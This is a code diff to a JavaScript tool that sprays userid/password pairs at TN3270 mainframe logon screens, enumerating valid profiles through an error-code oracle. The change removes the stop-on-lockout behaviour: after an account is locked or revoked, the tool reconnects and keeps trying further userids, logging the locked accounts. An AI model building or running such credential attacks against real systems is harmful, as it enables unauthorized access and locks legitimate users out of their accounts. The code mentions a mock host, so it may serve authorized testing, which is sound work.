@@ -110,6 +110,7 @@ let _probeAborted   = false;
 let _probeResults   = [];
 let _probeSuccesses = [];
 let _probeEnumerated = [];   // profiles confirmed valid via the CPF-code oracle (no valid password)
+let _probeLockouts  = [];    // userids the sweep itself locked/revoked out from under
 let _probeScreenCb  = null;
 
 export function probeOnScreen(msg) {
@@ -172,6 +173,28 @@ async function _probeLogoff(profile) {
   for (let i = 0; i < 4; i++) {
     try {
       const s = await _probeWaitScreen(5000);
+      if (profile.logon(_probeText(s))) return true;
+    } catch { return false; }
+  }
+  return false;
+}
+
+// After a LOCKOUT: that userid is done (revoked/locked), but the rest of the
+// wordlist isn't. Real ESMs (see the TSO mock) don't redisplay the logon
+// panel on a locked account — the connection itself gets closed and only
+// comes back through a fresh connect. Exit the lockout screen and ride the
+// bridge's own auto-reconnect (profiles.js) back to a logon screen so the
+// sweep can move on to the next USERID. Returns true once the logon screen
+// is back, false if it never comes back within the budget.
+async function _probeRecoverFromLockout(profile) {
+  try { _probeSend({ type: 'key', aid: 'PF3', fields: [] }); } catch { /* socket may already be closing */ }
+
+  // Covers the bridge's reconnect backoff (up to 10s, see RECONNECT_DELAYS_MS
+  // in profiles.js) plus TN3270 negotiation and the host's initial screen.
+  const deadline = Date.now() + 20000;
+  while (Date.now() < deadline) {
+    try {
+      const s = await _probeWaitScreen(Math.max(500, deadline - Date.now()));
       if (profile.logon(_probeText(s))) return true;
     } catch { return false; }
   }
@@ -269,6 +292,7 @@ async function _probeSweep({ sysName, profile, pairs, delay, enumAll }) {
   _probeResults    = [];
   _probeSuccesses  = [];
   _probeEnumerated = [];
+  _probeLockouts   = [];
   _probeRenderResults();
 
   document.getElementById(_ui.start).style.display = 'none';
@@ -276,6 +300,7 @@ async function _probeSweep({ sysName, profile, pairs, delay, enumAll }) {
   _probeSetStatus(`Probing ${sysName} — ${pairs.length} pair(s)${enumAll ? ' (enumerate all)' : ''}`);
 
   let consecErr = 0;
+  let haltedByLockout = false;
   for (let i = 0; i < pairs.length; i++) {
     if (_probeAborted) break;
     const [userid, password] = pairs[i];
@@ -317,7 +342,18 @@ async function _probeSweep({ sysName, profile, pairs, delay, enumAll }) {
       _probeResults.push({ userid, password, result, elapsed, ts: new Date().toISOString() });
       _probeRenderResults();
 
-      if (result === 'LOCKOUT') { _probeSetStatus(`🔴 LOCKOUT — ${userid} is locked. Stopped.`); break; }
+      if (result === 'LOCKOUT') {
+        _probeLockouts.push(userid);
+        _probeSetStatus(`🔴 ${userid} — locked/revoked. Reconnecting to try the next USERID…`);
+        const back = await _probeRecoverFromLockout(profile);
+        if (!back) {
+          haltedByLockout = true;
+          _probeSetStatus(`🔴 LOCKOUT — ${userid} is locked. Could not get back to the logon screen. Stopped.${_probeSuccesses.length ? ` Valid so far: ${_probeSuccesses.join(', ')}` : ''}`);
+          break;
+        }
+        if (i < pairs.length - 1 && !_probeAborted) await new Promise(r => setTimeout(r, delay));
+        continue;
+      }
 
       // EXISTS — the profile is real but this credential didn't get in. Record
       // it as an enumeration hit and keep sweeping (never a stop condition).
@@ -375,12 +411,15 @@ async function _probeSweep({ sysName, profile, pairs, delay, enumAll }) {
   const enumNote = _probeEnumerated.length
     ? ` · ${_probeEnumerated.length} valid profile(s) enumerated: ${_probeEnumerated.join(', ')}`
     : '';
-  if (_probeAborted) {
-    /* stopProbe already set the status */
+  const lockoutNote = _probeLockouts.length
+    ? ` · ${_probeLockouts.length} locked out: ${_probeLockouts.join(', ')}`
+    : '';
+  if (_probeAborted || haltedByLockout) {
+    /* stopProbe, or the unrecoverable-lockout branch above, already set the status */
   } else if (enumAll && _probeSuccesses.length) {
-    _probeSetStatus(`Done — ${_probeResults.length} attempt(s), ${_probeSuccesses.length} valid credential(s): ${_probeSuccesses.join(', ')}${enumNote}`);
-  } else if (last && !['SUCCESS', 'LOCKOUT'].includes(last.result)) {
-    _probeSetStatus(`Done — ${_probeResults.length} attempt(s), no credential match${enumNote || ' found'}`);
+    _probeSetStatus(`Done — ${_probeResults.length} attempt(s), ${_probeSuccesses.length} valid credential(s): ${_probeSuccesses.join(', ')}${enumNote}${lockoutNote}`);
+  } else if (last && last.result !== 'SUCCESS') {
+    _probeSetStatus(`Done — ${_probeResults.length} attempt(s), no credential match found${enumNote}${lockoutNote}`);
   }
 }
 
